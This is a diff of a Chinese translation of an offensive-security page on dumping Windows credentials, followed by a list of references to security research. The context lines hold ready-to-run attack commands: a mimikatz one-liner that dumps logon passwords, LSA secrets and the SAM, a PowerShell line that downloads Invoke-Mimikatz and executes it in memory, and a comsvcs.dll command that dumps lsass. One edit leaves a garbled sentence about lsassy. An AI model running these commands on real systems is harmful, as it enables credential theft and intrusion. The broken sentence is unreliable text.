@@ -18,9 +18,9 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**在** [**此页面**](credentials-mimikatz.md)了解 Mimikatz 的其他功能。
+**了解 Mimikatz 的其他功能，请查看** [**此页面**](credentials-mimikatz.md)。
 
-### Invoke-Mimikatz
+### <span class="translation-source-anchor" id="invoke-mimikatz"></span>调用 Mimikatz
 
 ```bash
 IEX (New-Object System.Net.Webclient).DownloadString('https://raw.githubusercontent.com/clymb3r/PowerShell/master/Invoke-Mimikatz/Invoke-Mimikatz.ps1')
@@ -94,7 +94,7 @@ mimikatz # sekurlsa::logonPasswords
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-**你可以使用** [**lssasy**](https://github.com/Hackndo/lsassy)自动执行此过程。
+**你可以通过** [**lssasy**](https://github.com/Hackndo/lsassy)。
 
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**使用任务管理器转储 lsass**
 
@@ -566,7 +566,7 @@ NCryptSignHash(...)
 
 - [1] [Unit 42 – 对多年未被发现、针对高价值行业的行动展开调查](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
 - [2] [0xdf – HTB/VulnLab JobTwo：通过 SMTP 进行 Word VBA 宏钓鱼 → hMailServer 凭据解密 → 利用 Veeam CVE-2023-27532 提权至 SYSTEM](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
-- [3] [Check Point Research – 深入 Ink Dragon：揭示隐蔽进攻行动的中继网络与内部运作](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
+- [3] [Check Point Research – 深入 Ink Dragon：揭示隐蔽攻击行动的中继网络与内部运作](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
 - [4] [Unit 42 – 通行密钥攻防：无密码身份验证中的新型攻击面](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
 - [5] [Chromium – `webauthn_credential_specifics.proto`](https://chromium.googlesource.com/chromium/src/+/main/components/sync/protocol/webauthn_credential_specifics.proto)
 - [6] [Microsoft – `NCryptCreatePersistedKey` / CNG 密钥存储](https://learn.microsoft.com/en-us/windows/win32/api/ncrypt/nf-ncrypt-ncryptcreatepersistedkey)
